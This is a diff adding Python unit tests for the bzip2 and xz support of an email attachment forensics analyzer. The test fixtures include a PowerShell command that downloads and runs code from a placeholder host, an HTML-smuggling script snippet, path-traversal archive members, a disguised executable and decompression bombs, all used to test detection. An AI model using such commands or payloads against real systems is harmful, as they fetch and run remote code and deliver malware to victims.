@@ -1,8 +1,13 @@
 """Phase 8.4 attachment forensics tests. Written, NOT executed by the author; verification is independent."""
+import builtins
+import bz2
 import gzip
 import hashlib
 import io
+import lzma
+import socket
 import tarfile
+import time
 import unittest
 from types import SimpleNamespace
 import zipfile
@@ -749,6 +754,327 @@ class EvidenceReportIntegrationTests(unittest.TestCase):
         with mock.patch.object(AF, "_analyze", side_effect=RuntimeError("x")):
             res = analyzer.analyze_email(b"From: a@example.test\r\nSubject: s\r\n\r\nhi", "t.eml")
         self.assertEqual(res["attachment_forensics"]["status"], "failed")
+
+
+class Phase86BzipXzTests(unittest.TestCase):
+    """Phase 8.6 BZIP2/XZ forensics. Written, NOT executed by the author; verification is independent."""
+    LONG = b"plain text content\n" * 50
+    RND = b"".join(hashlib.sha256(bytes([i])).digest() for i in range(400))          # incompressible, deterministic
+    HTML = b"<script>var d=atob('aGk=');var b=new Blob([d]);var u=URL.createObjectURL(b);var a=document.createElement('a');a.download='x';a.click();</script>"
+    KINDS = (("bzip2", ".bz2", bz2.compress), ("xz", ".xz", lzma.compress))
+
+    @staticmethod
+    def limit_names(res):
+        return [x.split(":")[0] for x in res["limits_hit"]]
+
+    def assertNotClean(self, res):
+        self.assertEqual(res["status"], "partial")
+        self.assertTrue(res["incomplete"])
+        self.assertTrue(res["limits_hit"])
+
+    # ---- identification
+    def test_structural_identification(self):
+        self.assertEqual(AF.identify(bz2.compress(b"x"), "x.dat")["type"], "bzip2")
+        self.assertEqual(AF.identify(lzma.compress(b"x"), "x.dat")["type"], "xz")
+        self.assertEqual(AF.identify(b"BZh9", "x.dat")["type"], "bzip2")
+        for d in (b"BZh0" + b"\xff" * 40, b"BZh" + b"\xff" * 40, b"\xfd7zXZ\x01" + b"\xff" * 40, b"\xfd7zX" + b"\xff" * 40):
+            self.assertNotIn(AF.identify(d, "x.bz2")["type"], ("bzip2", "xz"))
+        for ext in (".bz2", ".tbz2", ".tbz", ".xz", ".txz"):
+            self.assertEqual(AF.identify(b"hello world\n" * 5, "x" + ext)["type"], "text")      # an extension alone never identifies
+
+    def test_misleading_extensions(self):
+        for ext_name in ("report.pdf", "notes.txt", "pic.png"):
+            res = run((ext_name, bz2.compress(self.LONG)))
+            self.assertEqual(res["attachments"][0]["detected_type"], "bzip2")
+            self.assertIn("extension_signature_mismatch", subtypes(res))
+            res = run((ext_name, lzma.compress(self.LONG)))
+            self.assertEqual(res["attachments"][0]["detected_type"], "xz")
+            self.assertIn("extension_signature_mismatch", subtypes(res))
+        for name in ("a.bz2", "a.xz", "a.tbz2", "a.txz"):                          # compressed-looking name, plain content: never decompressed
+            res = run((name, b"plain text content\n" * 20))
+            self.assertEqual(res["attachments"][0]["detected_type"], "text")
+            self.assertNotIn("malformed_archive", subtypes(res))
+        res = run(("invoice.pdf.bz2", bz2.compress(PE)))                           # inner name is only a hint; content decides
+        self.assertTrue(any(f["subtype"] == "executable_content" and f["member_path"] == "invoice.pdf" for f in res["findings"]))
+        self.assertIn("extension_signature_mismatch", subtypes(res))
+
+    # ---- valid streams
+    def test_valid_text_streams_are_clean(self):
+        for kind, ext, comp in self.KINDS:
+            res = run(("a.txt" + ext, comp(self.LONG)))
+            a = res["attachments"][0]
+            self.assertEqual((a["detected_type"], a["status"], res["status"]), (kind, "inspected", "ok"), kind)
+            self.assertEqual(res["findings"], [], kind)
+            self.assertEqual(res["limits_hit"], [], kind)
+
+    def test_empty_and_small_files(self):
+        for kind, ext, comp in self.KINDS:
+            for payload in (b"", b"x", b"hello\n"):
+                res = run(("s.txt" + ext, comp(payload)))
+                self.assertEqual(res["status"], "ok", (kind, payload))
+                self.assertEqual(res["findings"], [], (kind, payload))
+
+    # ---- wrapped TAR / ZIP / members
+    def test_bzip2_and_xz_tar_members_and_paths(self):
+        members = [("../x.txt", b"x"), ("s.vbs", b"WScript.Echo 1"), ("run.exe", PE), ("photo.jpg", PE)]
+        for kind, name, comp in (("bzip2", "a.tbz2", bz2.compress), ("bzip2", "a.tar.bz2", bz2.compress), ("xz", "a.txz", lzma.compress), ("xz", "a.tar.xz", lzma.compress)):
+            res = run((name, comp(make_tar(members))))
+            self.assertEqual(res["attachments"][0]["detected_type"], kind)
+            self.assertEqual(res["attachments"][0]["archive"]["inner_type"], "tar")
+            self.assertEqual(find(res, "path_traversal")[0]["severity"], "high", name)
+            self.assertIn("executable_or_script_members", subtypes(res), name)
+            self.assertIn("member_type_or_size_mismatch", subtypes(res), name)
+            self.assertTrue(any(f["subtype"] == "executable_content" and f["member_path"] == "a.tar!run.exe" for f in res["findings"]), name)
+
+    def test_nested_zip_and_tar_member_paths(self):
+        for kind, ext, comp in self.KINDS:
+            res = run(("n.tar" + ext, comp(make_tar([("inner.zip", make_zip([("../x.txt", b"x")]))]))))
+            self.assertTrue(any(f["subtype"] == "path_traversal" and f["member_path"] == "n.tar!inner.zip" for f in res["findings"]), kind)
+            self.assertEqual(res["attachments"][0]["archive"]["nested_archives"], 1, kind)
+            res = run(("z.zip" + ext, comp(make_zip([("../x.txt", b"x")]))))                  # ZIP straight inside the stream
+            self.assertTrue(any(f["subtype"] == "path_traversal" and f["member_path"] == "z.zip" for f in res["findings"]), kind)
+            inner_tar = make_tar([("deep/../../x.txt", b"x")])
+            res = run(("n.tar.bz2" + ext, comp(bz2.compress(inner_tar))))                    # compression layered on compression
+            self.assertIn("path_traversal", subtypes(res), kind)
+            self.assertGreaterEqual(res["attachments"][0]["archive"]["nested_archives"], 1, kind)
+
+    def test_html_pdf_and_script_members(self):
+        pdf = b"%PDF-1.4\n1 0 obj << /OpenAction << /S /JavaScript /JS (x) >> >> endobj"
+        ps = b"powershell -enc AAAA; IEX (New-Object Net.WebClient).DownloadString('http://x.example.test/a')"
+        for kind, ext, comp in self.KINDS:
+            res = run(("h.tar" + ext, comp(make_tar([("page.html", self.HTML)]))))
+            f = find(res, "html_smuggling_in_member")[0]
+            self.assertEqual((f["classification"], f["member_path"]), ("suspicious_indicator", "h.tar!page.html"), kind)
+            res = run(("p.html" + ext, comp(self.HTML)))                                      # HTML straight inside the stream
+            self.assertEqual(find(res, "html_smuggling_in_member")[0]["member_path"], "p.html", kind)
+            res = run(("p.tar" + ext, comp(make_tar([("a.pdf", pdf), ("r.ps1", ps)]))))
+            self.assertIn("pdf_active_content", subtypes(res), kind)
+            self.assertIn("script_content", subtypes(res), kind)
+            res = run(("r.ps1" + ext, comp(ps)))
+            self.assertIn("script_content", subtypes(res), kind)
+
+    def test_sparse_tar_inside_wrapper_stays_partial(self):
+        for kind, ext, comp in self.KINDS:
+            res = run(("s.tar" + ext, comp(make_sparse_tar())))
+            self.assertNotClean(res)
+            self.assertIn("sparse_member_not_inspected", subtypes(res), kind)
+
+    # ---- truncated / invalid / corrupt / checksum
+    def test_truncated_streams_are_not_clean(self):
+        for kind, ext, comp in self.KINDS:
+            good = comp(self.RND)
+            res = run(("t" + ext, good[:len(good) // 2]))
+            self.assertNotClean(res)
+            self.assertIn("truncated_" + kind, subtypes(res), kind)
+            self.assertTrue(any(x.startswith(kind + "_stream_incomplete") for x in res["limits_hit"]), kind)
+            self.assertEqual(res["attachments"][0]["status"], "partial", kind)
+            res = run(("t.tar" + ext, comp(make_tar([("a.bin", self.RND)]))[:200]))
+            self.assertNotClean(res)
+
+    def test_invalid_header_and_corrupt_streams_are_uninspected(self):
+        for kind, bad in (("bzip2", b"BZh9" + b"\xff" * 40), ("xz", b"\xfd7zXZ\x00" + b"\xff" * 40)):
+            res = run(("c.dat", bad))
+            self.assertEqual(res["attachments"][0]["detected_type"], kind)
+            self.assertNotClean(res)
+            self.assertEqual(res["attachments"][0]["status"], "unsupported", kind)
+            self.assertIn("malformed_archive", subtypes(res), kind)
+            self.assertTrue(any(x.startswith("unsupported:corrupt_" + kind) for x in res["limits_hit"]), kind)
+
+    @staticmethod
+    def break_check(kind, stream):
+        """Flip one byte of the stored integrity value only (BZIP2: first block CRC at offset 10; XZ: CRC64 field just before the Index), leaving the data intact."""
+        b = bytearray(stream)
+        if kind == "bzip2":
+            b[10] ^= 0x55
+        else:
+            index_size = (int.from_bytes(bytes(b[-8:-4]), "little") + 1) * 4
+            b[len(b) - 12 - index_size - 8] ^= 0x55
+        return bytes(b)
+
+    def test_checksum_failures_are_uninspected_not_recovered(self):
+        for kind, ext, comp in self.KINDS:
+            res = run(("k" + ext, self.break_check(kind, comp(self.RND))))
+            self.assertNotClean(res)
+            self.assertEqual(res["attachments"][0]["status"], "unsupported", kind)
+            self.assertIn("malformed_archive", subtypes(res), kind)
+            self.assertTrue(any(x.startswith("unsupported:corrupt_" + kind) for x in res["limits_hit"]), kind)
+            res = run(("k.tar" + ext, self.break_check(kind, comp(make_tar([("../x.txt", b"x"), ("r.exe", PE)])))))      # intact data, bad checksum: members must NOT be reported
+            self.assertNotClean(res)
+            self.assertNotIn("path_traversal", subtypes(res), kind)
+            self.assertNotIn("executable_content", subtypes(res), kind)
+
+    def test_data_corruption_is_never_clean(self):
+        for kind, ext, comp in self.KINDS:
+            good = bytearray(comp(self.RND))
+            good[len(good) // 2] ^= 0x55
+            res = run(("k" + ext, bytes(good)))
+            self.assertNotClean(res)
+            self.assertTrue(subtypes(res) & {"malformed_archive", "truncated_" + kind}, kind)
+
+    # ---- limits
+    def test_decoder_output_is_always_bounded(self):
+        for kind, _, comp in self.KINDS:
+            bomb = comp(b"\0" * (3 * 1024 * 1024))
+            out, state, tail = AF._decompress_bounded(kind, bomb, 1000, AF._Budget())
+            self.assertEqual((len(out), state, tail), (1000, "over_limit", b""), kind)
+            self.assertEqual(AF._decompress_bounded(kind, comp(b"x" * 1000), 1000, AF._Budget())[1:], ("complete", b""), kind)
+            self.assertEqual(AF._decompress_bounded(kind, comp(b"x" * 1000), 999, AF._Budget())[1], "over_limit", kind)
+        calls = []
+        real = bz2.BZ2Decompressor
+
+        class Spy:
+            def __init__(self):
+                self._d = real()
+
+            def decompress(self, data, max_length=-1):
+                calls.append(max_length)
+                return self._d.decompress(data, max_length)
+
+            def __getattr__(self, n):
+                return getattr(self._d, n)
+        with mock.patch.object(AF.bz2, "BZ2Decompressor", Spy):
+            AF._decompress_bounded("bzip2", bz2.compress(b"\0" * (3 * 1024 * 1024)), 2 * 1024 * 1024, AF._Budget())
+        self.assertTrue(calls)
+        self.assertTrue(all(0 < m <= AF._STEP for m in calls))
+
+    def test_decompression_bomb_ratio_and_output_limit(self):
+        for kind, ext, comp in self.KINDS:
+            bomb = comp(b"\0" * (3 * 1024 * 1024))
+            self.assertIn("suspicious_compression_ratio", subtypes(run(("b" + ext, bomb))), kind)
+            with mock.patch.object(AF, "MAX_ARCHIVE_DECOMPRESSED", 1024 * 1024):
+                res = run(("b" + ext, bomb))
+            self.assertNotClean(res)
+            self.assertIn("decompression_limit_reached", subtypes(res), kind)
+            self.assertTrue(any(x.startswith("archive_decompressed_bytes_limit") for x in res["limits_hit"]), kind)
+            huge = comp(b"\0" * (20 * 1024 * 1024))                                          # far above the (patched) per-archive cap
+            with mock.patch.object(AF, "MAX_ARCHIVE_DECOMPRESSED", 4 * 1024 * 1024):
+                res = run(("h" + ext, huge))
+            self.assertNotClean(res)
+            self.assertIn("decompression_limit_reached", subtypes(res), kind)
+            self.assertEqual(res["attachments"][0]["archive"]["declared_uncompressed_total"], 4 * 1024 * 1024)
+
+    def test_xz_decoder_memory_limit(self):
+        with mock.patch.object(AF, "_XZ_MEMLIMIT", 4096):
+            res = run(("m.xz", lzma.compress(self.LONG)))
+        self.assertNotClean(res)
+        self.assertIn("decompression_limit_reached", subtypes(res))
+        self.assertNotIn("malformed_archive", subtypes(res))
+        self.assertTrue(any(x.startswith("xz_memory_limit") for x in res["limits_hit"]))
+
+    def test_total_decompression_budget(self):
+        data = make_tar([("a.bin", b"A" * 1000), ("b.bin", b"B" * 1000), ("c.bin", b"C" * 1000)])
+        for kind, ext, comp in self.KINDS:
+            with mock.patch.object(AF, "MAX_TOTAL_DECOMPRESS", 1500):
+                res = run(("t.tar" + ext, comp(data)))
+            self.assertNotClean(res)
+            with mock.patch.object(AF, "MAX_TOTAL_DECOMPRESS", 60):                          # outer layer fits, inner payload does not
+                res = run(("t.tar" + ext + ext, comp(comp(b"A" * 2000))))
+            self.assertNotClean(res)
+            self.assertTrue(any(x.startswith("archive_decompressed_bytes_limit") or x.startswith("decompression_budget_limit") for x in res["limits_hit"]), kind)
+
+    def test_depth_and_nesting_limits(self):
+        for kind, ext, comp in self.KINDS:
+            data = b"x" * 100
+            for _ in range(AF.MAX_DEPTH + 2):
+                data = comp(data)
+            res = run(("d" + ext, data))
+            self.assertNotClean(res)
+            self.assertTrue(any(x.startswith("archive_depth_limit") for x in res["limits_hit"]), kind)
+            with mock.patch.object(AF, "MAX_NESTED", 1):
+                res = run(("n" + ext, comp(comp(comp(b"x" * 100)))))
+            self.assertNotClean(res)
+            self.assertTrue(any(x.startswith("nested_archive_limit") for x in res["limits_hit"]), kind)
+        mixed = lzma.compress(bz2.compress(lzma.compress(bz2.compress(lzma.compress(b"x" * 100)))))
+        self.assertNotClean(run(("mixed.xz", mixed)))
+
+    def test_time_limit(self):
+        for kind, ext, comp in self.KINDS:
+            with mock.patch.object(AF, "MAX_SECONDS", -1):
+                res = run(("t" + ext, comp(self.LONG)))
+            self.assertNotClean(res)
+            self.assertTrue(any(x.startswith("attachment_time_limit") for x in res["limits_hit"]), kind)
+            b = AF._Budget()
+            b.deadline = time.monotonic() - 1
+            self.assertEqual(AF._decompress_bounded(kind, comp(self.LONG), 1 << 20, b), (b"", "time_limit", b""))
+            b = AF._Budget()
+            b.expired = mock.Mock(side_effect=[False, True])                                 # deadline passes between decoder steps of one stream
+            out, state, _ = AF._decompress_bounded(kind, comp(b"\0" * (3 * 1024 * 1024)), 8 * 1024 * 1024, b)
+            self.assertEqual((out, state), (b"", "time_limit"), kind)
+
+    # ---- trailing bytes / concatenated streams
+    def test_trailing_bytes_are_reported_and_partial(self):
+        for kind, ext, comp in self.KINDS:
+            res = run(("t" + ext, comp(self.LONG) + b"junk-appended"))
+            self.assertNotClean(res)
+            f = find(res, kind + "_trailing_data")[0]
+            self.assertEqual(f["observed"]["trailing_bytes"], len(b"junk-appended"))
+            self.assertFalse(f["observed"]["next_stream_header"])
+            self.assertTrue(any(x.startswith(kind + "_trailing_data_not_inspected") for x in res["limits_hit"]), kind)
+            self.assertNotIn(kind + "_concatenated_stream", subtypes(res))
+
+    def test_concatenated_streams_are_reported_not_inspected(self):
+        for kind, ext, comp in self.KINDS:
+            res = run(("c" + ext, comp(self.LONG) + comp(PE)))
+            self.assertNotClean(res)
+            self.assertTrue(find(res, kind + "_concatenated_stream")[0]["observed"]["next_stream_header"], kind)
+            self.assertTrue(any(x.startswith(kind + "_concatenated_stream_not_inspected") for x in res["limits_hit"]), kind)
+            self.assertNotIn("executable_content", subtypes(res))                              # the second stream was not decompressed
+
+    # ---- evidence integration and compatibility
+    def test_evidence_builder_integration(self):
+        import investigation_agent as ia
+        sid = ia.scan_id_for(b"x")
+        res = run(("a.tbz2", bz2.compress(make_tar([("../x.exe", PE)]))))
+        reg, fnd = ia.build_scan_evidence({"scan_id": sid, "attachment_forensics": res})
+        self.assertTrue([e for e in reg if e["type"] == "AF"])
+        self.assertEqual(ia.validate_scan_register({"scan_id": sid, "evidence_register": reg, "scan_findings": fnd}), [])
+        self.assertEqual([f["evidence_id"] for f in res["findings"]], ["AF%d" % n for n in range(1, len(res["findings"]) + 1)])
+        for kind, ext, comp in self.KINDS:
+            good = comp(self.RND)
+            part = run(("t" + ext, good[:len(good) // 2]))
+            reg, fnd = ia.build_scan_evidence({"scan_id": sid, "attachment_forensics": part})
+            self.assertTrue([f for f in fnd if f["kind"] == "uncertain"], kind)                # incomplete inspection becomes uncertainty, never clean
+            self.assertEqual(ia.validate_scan_register({"scan_id": sid, "evidence_register": reg, "scan_findings": fnd}), [])
+            clean = run(("a.txt" + ext, comp(self.LONG)))
+            reg, _ = ia.build_scan_evidence({"scan_id": sid, "attachment_forensics": clean})
+            self.assertFalse([e for e in reg if e["type"] == "AF"], kind)
+        md = "\n".join(report.attachment_forensics_md({"attachment_forensics": res}))
+        self.assertIn("path_traversal", md)
+
+    def test_deterministic_ids_and_phase_85_behaviour_unchanged(self):
+        a = run(("a.tar.bz2", bz2.compress(make_tar([("../x.txt", b"x")]))))
+        b = run(("a.tar.bz2", bz2.compress(make_tar([("../x.txt", b"x")]))))
+        self.assertEqual([(f["evidence_id"], f["subtype"], f["member_path"]) for f in a["findings"]], [(f["evidence_id"], f["subtype"], f["member_path"]) for f in b["findings"]])
+        res = run(("a.tgz", gzip.compress(make_tar([("../x.txt", b"x")]))))
+        self.assertIn("path_traversal", subtypes(res))
+        self.assertEqual(run(("c.tar", make_tar([("a.txt", b"hello world\n" * 5)])))["status"], "ok")
+        self.assertEqual(run(("g.txt.gz", gzip.compress(self.LONG)))["status"], "ok")
+
+    # ---- static / no side effects
+    def test_no_extraction_execution_network_or_writes(self):
+        real_open = builtins.open
+
+        def no_write_open(file, mode="r", *a, **k):
+            if any(c in str(mode) for c in "wax+"):
+                raise AssertionError("filesystem write attempted")
+            return real_open(file, mode, *a, **k)
+        data = [("a.tar.bz2", bz2.compress(make_tar([("../x.txt", b"x"), ("r.exe", PE)]))), ("a.tar.xz", lzma.compress(make_tar([("../x.txt", b"x"), ("r.exe", PE)]))),
+                ("z.zip.xz", lzma.compress(make_zip([("a.txt", b"x")]))), ("c.bz2", bz2.compress(self.LONG) + bz2.compress(self.LONG))]
+        with mock.patch.object(tarfile.TarFile, "extract", side_effect=AssertionError("extract")), mock.patch.object(tarfile.TarFile, "extractfile", side_effect=AssertionError("extractfile")), \
+                mock.patch.object(tarfile.TarFile, "extractall", side_effect=AssertionError("extractall")), mock.patch.object(zipfile.ZipFile, "extractall", side_effect=AssertionError("extractall")), \
+                mock.patch.object(zipfile.ZipFile, "extract", side_effect=AssertionError("extract")), mock.patch.object(socket.socket, "connect", side_effect=AssertionError("network")), \
+                mock.patch.object(builtins, "open", no_write_open), mock.patch.object(bz2, "open", side_effect=AssertionError("bz2.open")), mock.patch.object(lzma, "open", side_effect=AssertionError("lzma.open")):
+            for name, d in data:
+                res = run((name, d))
+                for f in res["findings"]:
+                    self.assertFalse(f["provenance"]["extracted_to_disk"])
+                    self.assertFalse(f["provenance"]["executed_content"])
+                    self.assertFalse(f["provenance"]["network_used"])
+
+    def test_source_uses_only_bounded_stdlib_decoders(self):
+        src = open(AF.__file__, encoding="utf-8").read()
+        for bad in ("bz2.decompress(", "lzma.decompress(", "BZ2File", "LZMAFile", "bz2.open(", "lzma.open("):
+            self.assertNotIn(bad, src, bad)
 
 
 class SourceSafetyTests(unittest.TestCase):
